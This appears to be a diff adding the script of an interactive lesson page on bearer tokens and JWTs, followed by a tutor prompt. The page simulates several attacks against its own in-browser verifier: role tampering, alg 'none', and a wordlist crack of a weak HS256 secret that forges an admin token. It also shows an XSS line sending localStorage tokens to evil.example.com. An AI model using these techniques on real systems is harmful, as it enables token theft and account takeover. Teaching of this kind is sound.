+      : 'HTTP/1.1 401 Unauthorized\nWWW-Authenticate: Bearer error="invalid_token", error_description="' + r.why + '"';
+  }
+
+  // The API's verifier: pinned algorithm, recomputed signature, then claims. Stops at the first failure.
+  async function verifyHS(token, secret) {
+    var checks = [], r = { ok: false, checks: checks, why: '', payload: null };
+    function fail(text, why) { checks.push({ ok: false, text: text }); r.why = why; return r; }
+    function pass(text) { checks.push({ ok: true, text: text }); }
+    var parts = String(token).split('.');
+    if (parts.length !== 3) return fail('Expected three dot-separated parts, got ' + parts.length + '.', 'Malformed token');
+    var h, p;
+    try { h = JSON.parse(unb64uStr(parts[0])); p = JSON.parse(unb64uStr(parts[1])); }
+    catch (e) { return fail('Header or payload is not base64url-encoded JSON.', 'Malformed token'); }
+    if (!h || typeof h !== 'object' || !p || typeof p !== 'object') return fail('Header and payload must be JSON objects.', 'Malformed token');
+    pass('Split into header.payload.signature and decoded');
+    if (h.alg !== 'HS256') return fail('Header says alg "' + h.alg + '". This API only accepts HS256, so it stops here. The token does not get to choose.', 'Unsupported algorithm');
+    pass('alg is HS256, the one algorithm this API accepts');
+    var expect;
+    try { expect = b64u(await hmac(secret, parts[0] + '.' + parts[1])); }
+    catch (e) { return fail(e.message === 'nosecret' ? 'The API has no key (the bench secret is empty).' : 'WebCrypto is not available in this browser.', 'Server error'); }
+    if (expect !== parts[2]) return fail('Recomputed HMAC-SHA256(key, header.payload) = ' + clip(expect, 16) + ', but the token carries ' + (parts[2] ? clip(parts[2], 16) : '(nothing)') + '.', 'The signature is invalid');
+    pass('Signature matches: HMAC-SHA256(key, header.payload) = ' + clip(expect, 16));
+    if (typeof p.exp !== 'number' || nowS() >= p.exp) return fail('exp ' + (typeof p.exp === 'number' ? iso(p.exp) + ' was ' + rel(p.exp) : 'is missing') + '.', 'The access token expired');
+    pass('exp ' + iso(p.exp) + ' is ' + rel(p.exp));
+    var auds = Array.isArray(p.aud) ? p.aud : [p.aud];
+    if (p.iss !== ISS) return fail('iss is "' + p.iss + '", expected "' + ISS + '".', 'Unknown issuer');
+    if (auds.indexOf(AUD) < 0) return fail('aud is "' + p.aud + '", expected "' + AUD + '".', 'Wrong audience');
+    pass('iss and aud match this API');
+    r.ok = true; r.payload = p;
+    return r;
+  }
+
+  /* ---------- Bench ---------- */
+  var bench = { ok: false, token: '', hb: '', pb: '', sig: '', header: null, payload: null };
+  var benchSeq = 0;
+  var CLAIMS = ['sub', 'name', 'role', 'iss', 'aud'];
+
+  function setDefaults() {
+    $('hdr').value = '{\n  "alg": "HS256",\n  "typ": "JWT"\n}';
+    $('c-sub').value = 'user-1029';
+    $('c-name').value = 'Alice';
+    $('c-role').value = 'user';
+    $('c-iss').value = ISS;
+    $('c-aud').value = AUD;
+    $('secret').value = WEAK;
+    setTimes();
+  }
+  function setTimes() { var t = nowS(); $('c-iat').value = String(t); $('c-exp').value = String(t + 900); }
+
+  function readBench() {
+    var h, p = {}, err = '';
+    try { h = JSON.parse($('hdr').value); if (!h || typeof h !== 'object' || Array.isArray(h)) throw 0; }
+    catch (e) { err = 'The header is not a valid JSON object.'; }
+    CLAIMS.forEach(function (n) { p[n] = $('c-' + n).value; });
+    ['iat', 'exp'].forEach(function (n) {
+      var v = $('c-' + n).value.trim();
+      if (!/^\d{1,12}$/.test(v)) err = err || n + ' must be a whole number of seconds since 1970 (Unix time).';
+      else p[n] = Number(v);
+    });
+    return { h: h, p: p, err: err };
+  }
+
+  async function renderBench() {
+    var my = ++benchSeq, r = readBench();
+    $('iat-h').textContent = /^\d+$/.test($('c-iat').value.trim()) ? iso(Number($('c-iat').value)) : '';
+    $('exp-h').textContent = /^\d+$/.test($('c-exp').value.trim()) ? iso(Number($('c-exp').value)) + ' (' + rel(Number($('c-exp').value)) + ')' : '';
+    var err = r.err;
+    if (!err && !$('secret').value) err = 'Enter a secret: HMAC needs a key.';
+    if (!err && !subtle) err = 'This browser has no WebCrypto (crypto.subtle), so it cannot sign.';
+    var hj = r.h ? JSON.stringify(r.h) : '', pj = JSON.stringify(r.p);
+    $('o-hj').textContent = hj; $('o-hb').textContent = hj ? b64uStr(hj) : '';
+    $('o-pj').textContent = pj; $('o-pb').textContent = r.err ? '' : b64uStr(pj);
+    var warn = '';
+    if (r.h && r.h.alg !== 'HS256') warn = 'This bench always signs with HMAC-SHA256, whatever the header says. The API below accepts only HS256, so it will reject this token.';
+    $('bench-warn').textContent = warn; show('bench-warn', !!warn && !err);
+    if (err) {
+      bench.ok = false;
+      $('bench-err').textContent = err; show('bench-err', true);
+      $('o-hex').textContent = ''; $('o-sb').textContent = ''; $('o-tok').textContent = '';
+      renderWire();
+      return;
+    }
+    var hb = b64uStr(hj), pb = b64uStr(pj), mac;
+    try { mac = await hmac($('secret').value, hb + '.' + pb); } catch (e) { return; }
+    if (my !== benchSeq) return;
+    show('bench-err', false);
+    bench = { ok: true, hb: hb, pb: pb, sig: b64u(mac), header: r.h, payload: r.p };
+    bench.token = hb + '.' + pb + '.' + bench.sig;
+    $('o-hex').textContent = hex(mac);
+    $('o-sb').textContent = bench.sig;
+    $('o-tok').innerHTML = color(bench.token);
+    renderWire();
+  }
+  window.__bench = function () { return { token: bench.token, secret: $('secret').value, ok: bench.ok }; };
+
+  ['hdr', 'c-sub', 'c-name', 'c-role', 'c-iss', 'c-aud', 'c-iat', 'c-exp', 'secret'].forEach(function (id) {
+    $(id).addEventListener('input', function () { resetCrack(); renderBench(); });
+  });
+  $('b-now').addEventListener('click', function () { setTimes(); renderBench(); });
+  $('b-strong').addEventListener('click', function () { $('secret').value = b64u(rand(32)); resetCrack(); renderBench(); });
+  $('b-weak').addEventListener('click', function () { $('secret').value = WEAK; resetCrack(); renderBench(); });
+
+  /* ---------- Decoder ---------- */
+  function decode() {
+    var t = $('dec-in').value.trim().replace(/^Bearer\s+/i, ''), parts = t.split('.'), err = '';
+    var hOut = '', pOut = '', note = '';
+    if (!t) err = 'Paste a token, or load the one from the bench.';
+    else if (parts.length !== 3) err = 'A JWT has three parts separated by dots. This has ' + parts.length + '.';
+    else {
+      try { hOut = JSON.stringify(JSON.parse(unb64uStr(parts[0])), null, 2); } catch (e) { err = 'The first part is not base64url-encoded JSON.'; }
+      var p;
+      try { p = JSON.parse(unb64uStr(parts[1])); pOut = JSON.stringify(p, null, 2); } catch (e) { err = err || 'The second part is not base64url-encoded JSON.'; }
+      var sigLen = 0;
+      try { sigLen = unb64u(parts[2]).length; } catch (e) { sigLen = -1; }
+      note = 'Signature: ' + (sigLen < 0 ? 'not valid base64url' : sigLen + ' bytes') + ', not checked. ';
+      if (p && typeof p.exp === 'number') note += 'exp ' + iso(p.exp) + ' (' + rel(p.exp) + ')' + (nowS() >= p.exp ? ', expired.' : '.');
+    }
+    $('dec-err').textContent = err; show('dec-err', !!err);
+    $('dec-h').textContent = hOut || '—';
+    $('dec-p').textContent = pOut || '—';
+    $('dec-note').textContent = note;
+  }
+  $('dec-in').addEventListener('input', decode);
+  $('b-load').addEventListener('click', function () { $('dec-in').value = bench.ok ? bench.token : ''; decode(); });
+
+  /* ---------- On the wire ---------- */
+  function wireToken() { return bench.ok ? color(bench.token) : 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ...'; }
+  function expiresIn() { return bench.ok && bench.payload ? bench.payload.exp - bench.payload.iat : 900; }
+  var steps = [
+    { name: '1. Log in', dir: 'right', cls: '', label: 'POST /login', memo: 'the password hash for alice, once',
+      text: 'The client sends the username and password once, to the login endpoint.',
+      msg: function () { return 'POST /login HTTP/1.1\nHost: api.example.com\nContent-Type: application/json\n\n{"username":"alice@example.com","password":"••••••••"}'; } },
+    { name: '2. Token', dir: 'left', cls: 'tokn', label: '200 + access_token', memo: 'nothing stored: it signed a token',
+      text: 'The server checks the password, then signs a token holding who alice is and when it expires. It stores nothing. The token comes back in the JSON body, not in a cookie.',
+      msg: function () { return 'HTTP/1.1 200 OK\nContent-Type: application/json\nCache-Control: no-store\n\n{"access_token":"' + wireToken() + '",\n "token_type":"Bearer","expires_in":' + expiresIn() + '}'; } },
+    { name: '3. Use it', dir: 'right', cls: 'tokn', label: 'Authorization: Bearer', memo: '(request in flight)',
+      text: 'On every request the client puts the token in the Authorization header with the Bearer scheme. The client code does this itself; the browser does not add it automatically the way it adds cookies.',
+      msg: function () { return 'GET /reports HTTP/1.1\nHost: api.example.com\nAuthorization: Bearer ' + wireToken(); } },
+    { name: '4. Verify', dir: 'left', cls: 'good', label: '200 OK', memo: 'nothing: signature + exp checked locally',
+      text: 'The API recomputes the signature with its key and checks exp, iss and aud. If all pass, the claims inside are trusted. No cookie, no session table, no database call.',
+      msg: function () { return 'HTTP/1.1 200 OK\nContent-Type: application/json\n\n{"reports":[{"id":1,"title":"Q3 summary"}]}'; } },
+    { name: '5. Expired', dir: 'left', cls: 'bad', label: '401 invalid_token', memo: 'nothing: exp is in the past',
+      text: 'After exp, the same header is refused. The 401 says why in WWW-Authenticate (RFC 6750). The client must log in again or use a refresh token.',
+      msg: function () { return 'GET /reports HTTP/1.1\nAuthorization: Bearer ' + wireToken() + '\n\nHTTP/1.1 401 Unauthorized\nWWW-Authenticate: Bearer error="invalid_token", error_description="The access token expired"'; } }
+  ];
+  var wire = { step: 0 }, raf = 0;
+  function movePacket(dir, animate) {
+    var from = dir === 'right' ? 265 : 455, to = dir === 'right' ? 455 : 265, pkt = $('pkt');
+    cancelAnimationFrame(raf);
+    if (!animate || reduce) { pkt.setAttribute('transform', 'translate(' + to + ' 0)'); return; }
+    var t0 = null;
+    function frame(t) {
+      if (t0 === null) t0 = t;
+      var p = Math.min(1, (t - t0) / 800), e = p < .5 ? 2 * p * p : 1 - Math.pow(-2 * p + 2, 2) / 2;
+      pkt.setAttribute('transform', 'translate(' + (from + (to - from) * e) + ' 0)');
+      if (p < 1) raf = requestAnimationFrame(frame);
+    }
+    raf = requestAnimationFrame(frame);
+  }
+  function renderWire(animate) {
+    var s = steps[wire.step];
+    $('dir').textContent = s.dir === 'right' ? 'request →' : '← response';
+    $('pkt').setAttribute('class', 'pkt ' + s.cls);
+    $('pkt-label').textContent = s.label;
+    $('memo-1').textContent = s.memo;
+    if (animate !== undefined) movePacket(s.dir, animate);
+    $('step-text').textContent = s.text;
+    $('step-msg').innerHTML = s.msg();
+    var btns = $('steps').children;
+    for (var i = 0; i < btns.length; i++) {
+      if (i === wire.step) btns[i].setAttribute('aria-current', 'step'); else btns[i].removeAttribute('aria-current');
+    }
+    $('prev').disabled = wire.step === 0;
+    $('next').textContent = wire.step === steps.length - 1 ? 'Start over' : 'Next step';
+  }
+  steps.forEach(function (s, i) {
+    var b = document.createElement('button');
+    b.type = 'button'; b.textContent = s.name;
+    b.addEventListener('click', function () { wire.step = i; renderWire(true); });
+    $('steps').appendChild(b);
+  });
+  $('next').addEventListener('click', function () { wire.step = (wire.step + 1) % steps.length; renderWire(true); });
+  $('prev').addEventListener('click', function () { if (wire.step > 0) { wire.step--; renderWire(true); } });
+
+  /* ---------- Attack the verifier ---------- */
+  var vSeq = 0;
+  async function sendToApi(kind) {
+    var my = ++vSeq, token, what, secret = $('secret').value;
+    if (!bench.ok) {
+      $('v-what').textContent = 'Fix the bench first: it has no valid token right now.';
+      show('v-tok', false); $('v-trace').innerHTML = ''; show('v-res', false); show('v-http', false);
+      return;
+    }
+    var p = JSON.parse(JSON.stringify(bench.payload));
+    if (kind === 'good') { token = bench.token; what = 'The genuine token from the bench, untouched.'; }
+    else if (kind === 'tamper') {
+      var to = p.role === 'admin' ? 'superadmin' : 'admin';
+      what = 'The attacker decoded the payload, changed role "' + p.role + '" to "' + to + '", re-encoded it, and kept the original signature. They do not know the key.';
+      p.role = to;
+      token = bench.hb + '.' + b64uStr(JSON.stringify(p)) + '.' + bench.sig;
+    } else if (kind === 'none') {
+      p.role = 'admin';
+      token = b64uStr(JSON.stringify({ alg: 'none', typ: 'JWT' })) + '.' + b64uStr(JSON.stringify(p)) + '.';
+      what = 'An unsecured JWT: header alg "none", role "admin", empty signature. Some early libraries trusted the header and skipped the check.';
+    } else {
+      var t = nowS(); p.iat = t - 3600; p.exp = t - 2700;
+      token = await signHS(bench.header, p, secret);
+      what = 'Correctly signed with the right key, but issued an hour ago with a 15-minute lifetime.';
+    }
+    var r = await verifyHS(token, secret);
+    if (my !== vSeq) return;
+    $('v-what').textContent = what;
+    $('v-tok').innerHTML = color(token); show('v-tok', true);
+    $('v-trace').innerHTML = traceHtml(r.checks);
+    $('v-res').className = 'result ' + (r.ok ? 'ok' : 'bad');
+    $('v-res').textContent = r.ok ? 'Accepted: the API trusts sub "' + r.payload.sub + '" with role "' + r.payload.role + '".' : 'Rejected: ' + r.why + '.';
+    show('v-res', true);
+    $('v-http').textContent = httpFor(r); show('v-http', true);
+  }
+  $('v-good').addEventListener('click', function () { sendToApi('good'); });
+  $('v-tamper').addEventListener('click', function () { sendToApi('tamper'); });
+  $('v-none').addEventListener('click', function () { sendToApi('none'); });
+  $('v-old').addEventListener('click', function () { sendToApi('old'); });
+
+  // Offline wordlist attack against the HS256 signature
+  var WORDS = ['123456', 'password', 'secret', 'changeme', 'qwerty', 'letmein', 'admin', 'jwt',
+    'jwtsecret', 'secretkey', 'mysecret', 'supersecret', 'test', 'default', 'key', 'private',
+    'token', 's3cr3t', 'your-secret-key', 'your-256-bit-secret', 'hunter2', 'welcome', 'Password1', 'trustno1'];
+  var crackRun = 0, timer = 0, cracked = null;
+  function resetCrack() {
+    crackRun++; clearTimeout(timer); cracked = null;
+    $('b-crack').disabled = false; $('b-forge').disabled = true;
+    $('guess').textContent = 'Ready to try a 24-word list against the bench token.';
+    show('crack-res', false); show('forge-tok', false); show('forge-res', false);
+  }
+  $('b-crack').addEventListener('click', function () {
+    resetCrack();
+    if (!bench.ok) { $('guess').textContent = 'The bench has no valid token to attack.'; return; }
+    var my = crackRun, input = bench.hb + '.' + bench.pb, target = bench.sig, i = 0;
+    $('b-crack').disabled = true;
+    async function tick() {
+      var w = WORDS[i], s = b64u(await hmac(w, input)), hit = s === target;
+      if (my !== crackRun) return;
+      $('guess').innerHTML = 'try <span class="cred">' + esc(w) + '</span> → ' + esc(s.slice(0, 14)) + '… ' + (hit ? 'MATCH' : 'no');
+      if (hit || i === WORDS.length - 1) {
+        $('crack-res').className = 'result ' + (hit ? 'bad' : 'ok');
+        $('crack-res').textContent = hit
+          ? 'Cracked after ' + (i + 1) + ' guesses: the secret is "' + w + '". The attacker can now sign any token they like.'
+          : 'Not in the list. All ' + WORDS.length + ' guesses missed, so this secret survives this list.';
+        show('crack-res', true);
+        $('b-crack').disabled = false;
+        if (hit) { cracked = w; $('b-forge').disabled = false; }
+        return;
+      }
+      i++;
+      timer = setTimeout(tick, reduce ? 0 : 90);
+    }
+    tick();
+  });
+  $('b-forge').addEventListener('click', async function () {
+    if (!cracked || !bench.ok) return;
+    var my = crackRun, p = JSON.parse(JSON.stringify(bench.payload)), t = nowS();
+    p.role = 'admin'; p.iat = t; p.exp = t + 86400;
+    var token = await signHS({ alg: 'HS256', typ: 'JWT' }, p, cracked);
+    var r = await verifyHS(token, $('secret').value);
+    if (my !== crackRun) return;
+    $('forge-tok').innerHTML = color(token); show('forge-tok', true);
+    $('forge-res').className = 'result ' + (r.ok ? 'bad' : 'ok');
+    $('forge-res').textContent = r.ok ? 'The API accepted it: role "admin", valid for 24 hours. Every check passed, because the signature is genuinely correct.' : 'Rejected: ' + r.why + '.';
+    show('forge-res', true);
+  });
+
+  /* ---------- Logging helper ---------- */
+  function Log(el, empty) { this.el = el; this.items = []; this.empty = empty; }
+  Log.prototype.add = function (kind, pill, text, msg) {
+    this.items.unshift({ kind: kind, pill: pill, text: text, msg: msg || '' });
+    if (this.items.length > 5) this.items.length = 5;
+    this.render();
+  };
+  Log.prototype.clear = function () { this.items = []; this.render(); };
+  Log.prototype.render = function () {
+    this.el.innerHTML = this.items.length ? this.items.map(function (e) {
+      return '<div class="entry"><span class="pill ' + e.kind + '">' + esc(e.pill) + '</span><div><p>' + esc(e.text) + '</p>' +
+        (e.msg ? '<pre>' + esc(e.msg) + '</pre>' : '') + '</div></div>';
+    }).join('') : '<div class="entry"><span class="pill info">start</span><div><p>' + esc(this.empty) + '</p></div></div>';
+  };
+
+  /* ---------- Stateless: two servers ---------- */
+  var lb = { next: 'A', count: { A: 0, B: 0 } }, lbSeq = 0;
+  var lbLog = new Log($('lb-log'), 'Send a few requests. They alternate between A and B.');
+  function renderLb(hot, fail) {
+    $('lb-next').textContent = lb.next;
+    ['A', 'B'].forEach(function (s) {
+      $('srv-' + s).className = 'box' + (hot === s ? ' hot' + (fail ? ' fail' : '') : '');
+      $('cnt-' + s).textContent = 'verified ' + lb.count[s] + ' · lookups 0';
+    });
+  }
+  $('lb-send').addEventListener('click', async function () {
+    var s = lb.next, my = ++lbSeq;
+    lb.next = s === 'A' ? 'B' : 'A';
+    if (!bench.ok) { lbLog.add('bad', '401', 'No valid token in the bench to send.'); renderLb(s, true); return; }
+    var r = await verifyHS(bench.token, $('secret').value);
+    if (my !== lbSeq) return;
+    if (r.ok) {
+      lb.count[s]++;
+      lbLog.add('ok', '200', 'Server ' + s + ' checked the signature and exp with its own copy of the key. It trusts sub "' + r.payload.sub + '", role "' + r.payload.role + '". It never asked the other server or any store.',
+        'GET /reports\nAuthorization: Bearer ' + clip(bench.token, 40) + '\n→ 200 OK  (handled by server ' + s + ')');
+    } else {
+      lbLog.add('bad', '401', 'Server ' + s + ' rejected the bench token: ' + r.why + '. Both servers would give the same answer.',
+        'GET /reports\n→ 401 Unauthorized');
+    }
+    renderLb(s, !r.ok);
+  });
+  $('lb-reset').addEventListener('click', function () { lbSeq++; lb = { next: 'A', count: { A: 0, B: 0 } }; lbLog.clear(); renderLb(); });
+
+  /* ---------- Revocation sim ---------- */
+  var JTI = '4b1d9e07';
+  var rv, rLog = new Log($('r-log'), 'Have Alice log out, then let the attacker call the API.');
+  function rvFresh() { rv = { t: 0, browser: true, deny: rv ? rv.deny : false, list: [] }; }
+  rvFresh();
+  function renderRv() {
+    $('r-browser').innerHTML = rv.browser ? 'access_token = <span class="p-s">eyJ…</span>' : '<span style="color:var(--muted)">empty (logged out)</span>';
+    $('r-stolen').innerHTML = '<span class="p-s">eyJ…</span> jti ' + JTI;
+    $('r-clock').textContent = 't = ' + rv.t + ' min' + (rv.t >= 15 ? ' (expired)' : ' (' + (15 - rv.t) + ' left)');
+    $('r-list').innerHTML = !rv.deny ? '<span style="color:var(--muted)">off: no state</span>'
+      : rv.list.length ? 'jti ' + rv.list.join(', ') + ' until exp' : '<span style="color:var(--muted)">on, empty</span>';
+    $('r-deny').setAttribute('aria-pressed', String(rv.deny));
+    $('r-use').disabled = false;
+  }
+  $('r-logout').addEventListener('click', function () {
+    if (!rv.browser) { rLog.add('info', 'logout', 'Alice is already logged out.'); renderRv(); return; }
+    rv.browser = false;
+    if (rv.deny) {
+      rv.list.push(JTI);
+      rLog.add('ok', 'logout', 'The app deleted its copy and told the server, which wrote the token\'s jti into the shared denylist until it expires.',
+        'POST /logout\nAuthorization: Bearer eyJ…\n→ 204 No Content   (SET denylist:' + JTI + ' EX 900)');
+    } else {
+      rLog.add('info', 'logout', 'The app deleted the token from localStorage. The server has no session to delete, so there was nothing to tell it. Every other copy still works.',
+        'localStorage.removeItem("access_token")');
+    }
+    renderRv();
+  });
+  $('r-use').addEventListener('click', function () {
+    var msg = 'GET /reports\nAuthorization: Bearer eyJ… (jti ' + JTI + ')\n';
+    if (rv.t >= 15) {
+      rLog.add('ok', '401', 'At t = ' + rv.t + ' min the token is past exp. The stolen copy is finally dead, with no help from logout.',
+        msg + '→ 401 Unauthorized\n  WWW-Authenticate: Bearer error="invalid_token", error_description="The access token expired"');
+    } else if (rv.deny && rv.list.indexOf(JTI) >= 0) {
+      rLog.add('ok', '401', 'The API checked the shared denylist on this request and found the jti. Revoked, but every server now does a lookup on every request: the state is back.',
+        msg + '→ 401 Unauthorized\n  WWW-Authenticate: Bearer error="invalid_token", error_description="The access token was revoked"');
+    } else {
+      rLog.add('bad', '200', 'Signature and exp are fine, so the API says yes. ' + (rv.browser ? 'The attacker is Alice until t = 15 min.' : 'Alice logged out, but the token never found out.') +
+        (rv.deny && !rv.browser ? ' The denylist was switched on after her logout, so this jti is not in it.' : ''),
+        msg + '→ 200 OK');
+    }
+    renderRv();
+  });
+  $('r-tick').addEventListener('click', function () {
+    rv.t = Math.min(rv.t + 5, 20);
+    rLog.add('info', 'clock', 't = ' + rv.t + ' min.' + (rv.t >= 15 ? ' The token has passed exp.' : ''));
+    renderRv();
+  });
+  $('r-deny').addEventListener('click', function () {
+    rv.deny = !rv.deny;
+    if (!rv.deny) rv.list = [];
+    rLog.add('info', 'denylist', rv.deny ? 'Denylist on: logout now records the jti in a shared store, and every request checks it.' : 'Denylist off: back to fully stateless.');
+    renderRv();
+  });
+  $('r-reset').addEventListener('click', function () { rvFresh(); rLog.clear(); renderRv(); });
+
+  /* ---------- Storage: XSS vs CSRF ---------- */
+  var store = 'ls';
+  function storeResult(ok, text, msg) {
+    $('s-res').className = 'result ' + (ok ? 'ok' : 'bad'); $('s-res').textContent = text; show('s-res', true);
+    $('s-msg').textContent = msg; show('s-msg', true);
+  }
+  var segs = document.querySelectorAll('[data-store]');
+  for (var i = 0; i < segs.length; i++) segs[i].addEventListener('click', function (e) {
+    store = e.currentTarget.dataset.store;
+    for (var j = 0; j < segs.length; j++) segs[j].setAttribute('aria-pressed', String(segs[j].dataset.store === store));
+    show('s-res', false); show('s-msg', false);
+  });
+  $('s-xss').addEventListener('click', function () {
+    if (store === 'ls') storeResult(false, 'Stolen. Any script on the page can read localStorage, so the token leaves for the attacker\'s server and works from anywhere until exp.',
+      '// injected via an XSS bug\nfetch("https://evil.example.com/c?t=" +\n  localStorage.getItem("access_token"))\n\n→ GET https://evil.example.com/c?t=eyJhbGciOi…');
+    else storeResult(true, 'Not readable. HttpOnly cookies are invisible to JavaScript, so the token cannot be copied out. The script can still send requests from this page while it is open, so XSS is still serious.',
+      '// injected via an XSS bug\ndocument.cookie\n→ ""   (the HttpOnly access_token cookie is hidden)');
+  });
+  $('s-csrf').addEventListener('click', function () {
+    if (store === 'ls') storeResult(true, 'Refused. The browser never adds an Authorization header on its own, so the forged request arrives with no token.',
+      '<form action="https://api.example.com/transfer" method="POST">  (on evil.example.com)\n\nPOST /transfer HTTP/1.1\nHost: api.example.com\n(no Authorization header)\n\n→ 401 Unauthorized\n  WWW-Authenticate: Bearer');
+    else storeResult(false, 'The browser attaches cookies automatically, so the forged request can carry the token. Defend with SameSite=Lax or Strict on the cookie and an anti-CSRF token the attacker\'s page cannot read.',
+      '<form action="https://api.example.com/transfer" method="POST">  (on evil.example.com)\n\nPOST /transfer HTTP/1.1\nHost: api.example.com\nCookie: access_token=eyJhbGciOi…\n\n→ 200 OK unless SameSite or a CSRF token stops it');
+  });
+
+  /* ---------- RS256 + JWKS ---------- */
+  var RSA = { name: 'RSASSA-PKCS1-v1_5', hash: 'SHA-256' };
+  var TENANT = '00000000-0000-0000-0000-000000000000';
+  var rs = { ready: false }, rsSeq = 0;
+  async function rsNew() {
+    var my = ++rsSeq;
+    $('rs-trace').innerHTML = ''; show('rs-res', false);
+    if (!subtle) { $('rs-priv').textContent = 'This browser has no WebCrypto, so the RS256 demo cannot run.'; return; }
+    rs.ready = false;
+    $('rs-priv').textContent = 'generating a 2048-bit RSA key pair…';
+    var kp = await subtle.generateKey({ name: RSA.name, modulusLength: 2048, publicExponent: new Uint8Array([1, 0, 1]), hash: 'SHA-256' }, true, ['sign', 'verify']);
+    var jwk = await subtle.exportKey('jwk', kp.publicKey);
+    // kid = RFC 7638 thumbprint: SHA-256 of the required members in lexicographic order
+    var kid = b64u(new Uint8Array(await subtle.digest('SHA-256', enc.encode('{"e":"' + jwk.e + '","kty":"RSA","n":"' + jwk.n + '"}'))));
+    var t = nowS();
+    var header = { alg: 'RS256', typ: 'JWT', kid: kid };
+    var payload = { iss: 'https://login.microsoftonline.com/' + TENANT + '/v2.0', aud: 'api://reports.example.com', sub: 'user-1029',
+      tid: TENANT, name: 'Alice', preferred_username: 'alice@example.com', roles: ['Reports.Read'], iat: t, exp: t + 3600 };
+    var input = b64uStr(JSON.stringify(header)) + '.' + b64uStr(JSON.stringify(payload));
+    var sig = b64u(new Uint8Array(await subtle.sign(RSA, kp.privateKey, enc.encode(input))));
+    if (my !== rsSeq) return;
+    rs = { ready: true, pub: kp.publicKey, kid: kid, payload: payload, token: input + '.' + sig, jwk: jwk };
+    $('rs-priv').innerHTML = 'RSA 2048 · d, p, q: <span class="cred">••••••••</span> (never published)';
+    $('rs-tok').innerHTML = color(rs.token);
+    $('rs-jwks').textContent = 'GET https://login.microsoftonline.com/' + TENANT + '/discovery/v2.0/keys\n\n' +
+      JSON.stringify({ keys: [{ kty: 'RSA', use: 'sig', kid: kid, n: clip(jwk.n, 32), e: jwk.e }] }, null, 1);
+  }
+  async function rsVerify(token) {
+    var checks = [], ok = false, why = '';
+    var parts = token.split('.'), h = JSON.parse(unb64uStr(parts[0])), p = JSON.parse(unb64uStr(parts[1]));
+    if (h.alg !== 'RS256') { checks.push({ ok: false, text: 'alg must be RS256' }); return { checks: checks, ok: false, why: 'Unsupported algorithm' }; }
+    checks.push({ ok: true, text: 'alg is RS256, pinned for this issuer' });
+    if (h.kid !== rs.kid) { checks.push({ ok: false, text: 'No key with kid ' + h.kid + ' in the JWKS' }); return { checks: checks, ok: false, why: 'Unknown key' }; }
+    checks.push({ ok: true, text: 'kid ' + clip(h.kid, 14) + ' found in the cached JWKS' });
+    var good = await subtle.verify(RSA, rs.pub, unb64u(parts[2]), enc.encode(parts[0] + '.' + parts[1]));
+    if (!good) { checks.push({ ok: false, text: 'RSA signature check with the public key failed: header.payload is not what the issuer signed' }); why = 'The signature is invalid'; }
+    else {
+      checks.push({ ok: true, text: 'RSA signature verified with the public key' });
+      if (nowS() >= p.exp) { checks.push({ ok: false, text: 'exp is in the past' }); why = 'The access token expired'; }
+      else { checks.push({ ok: true, text: 'exp, iss (Entra tenant) and aud (this API) match' }); ok = true; }
+    }
+    return { checks: checks, ok: ok, why: why, payload: p };
+  }
+  async function rsCheck(tamper) {
+    if (!rs.ready) return;
+    var my = rsSeq, token = rs.token;
+    if (tamper) {
+      var parts = token.split('.'), p = JSON.parse(JSON.stringify(rs.payload));
+      p.roles = ['Reports.Admin'];
+      token = parts[0] + '.' + b64uStr(JSON.stringify(p)) + '.' + parts[2];
+    }
+    var r = await rsVerify(token);
+    if (my !== rsSeq) return;
+    $('rs-trace').innerHTML = traceHtml(r.checks);
+    $('rs-res').className = 'result ' + (r.ok ? 'ok' : 'bad');
+    $('rs-res').textContent = r.ok ? 'Accepted: roles ' + JSON.stringify(r.payload.roles) + '. The API did this with public data only.'
+      : 'Rejected: ' + r.why + '. Changing roles to ["Reports.Admin"] needs a new signature, and only the private key can make one.';
+    show('rs-res', true);
+  }
+  $('rs-new').addEventListener('click', rsNew);
+  $('rs-verify').addEventListener('click', function () { rsCheck(false); });
+  $('rs-tamper').addEventListener('click', function () { rsCheck(true); });
+
+  /* ---------- Start ---------- */
+  setDefaults();
+  renderWire(false);
+  lbLog.render(); renderLb();
+  rLog.render(); renderRv();
+  renderBench().then(function () { $('dec-in').value = bench.token; decode(); });
+  rsNew().catch(function () { $('rs-priv').textContent = 'Could not generate an RSA key in this browser.'; });
+})();
+</script>
+<script type="text/plain" id="learn-prompt">
+I am learning bearer tokens and JSON Web Tokens (JWT). Act as a patient tutor and help me understand it well enough to explain it to a coworker. This is one page in a series: Basic -> Digest -> Sessions + cookies -> Bearer tokens / JWT -> OAuth + OIDC -> SAML -> STS + roles -> SigV4 -> IAM policy evaluation -> Entra ID -> AWS end to end.
+
+Cover exactly these points:
+1. The bearer flow: POST /login with the password once; the server returns JSON such as {"access_token":"eyJ...","token_type":"Bearer","expires_in":900}; the client sends Authorization: Bearer eyJ... on every request; after expiry the API returns 401 with WWW-Authenticate: Bearer error="invalid_token", error_description="The access token expired". No cookie and no server-side lookup: whoever bears the token gets in.
+2. JWT structure: header.payload.signature, each part base64url-encoded. The header holds alg and typ. Claims such as sub, name, role, iss, aud, iat and exp (Unix seconds). For HS256, signature = HMAC-SHA256(secret, base64url(header) + "." + base64url(payload)).
+3. Encoding, not encryption: anyone can decode the header and payload without a key, the same idea as Basic's Base64. Never put secrets in a JWT, and remember that decoding is not verifying.
+4. How a correct verifier works: it pins the algorithm it expects instead of trusting the header, recomputes the signature with its own key, then checks exp, iss and aud. Changing role "user" to "admin" without re-signing fails the signature check. A token with alg "none" and an empty signature is rejected because the algorithm is pinned. An expired token gets a 401.
+5. Weak HS256 secrets: one captured token lets an attacker brute-force the secret offline with a wordlist, with no lockout, like the Digest offline attack. With the secret they can forge any token, such as one with role admin, and it passes every check. The key should be at least 256 random bits.
+6. Stateless scaling: two servers behind a load balancer both verify the token with the key from their own config, with no shared session store like the Redis the Sessions page needed. The catch with HS256 is that every verifier holds a key that can also mint tokens.
+7. The tradeoff: logout only deletes the client's copy and cannot revoke the token, so a stolen token works until exp. The fixes are short-lived access tokens (5 to 15 minutes) plus a longer-lived refresh token sent only to the token endpoint (POST /token with grant_type=refresh_token), which the server can revoke. A denylist of jti (JWT ID) values also works but brings back a shared store and a lookup on every request.
+8. Where the browser stores the token: localStorage can be read by any script, so an XSS bug can exfiltrate the token. An HttpOnly cookie hides it from JavaScript (though XSS can still act from the page), but the browser sends cookies automatically, so you then need CSRF protection such as SameSite=Lax or Strict and an anti-CSRF token. A token in the Authorization header is not sent by a cross-site form, so it is not exposed to CSRF.
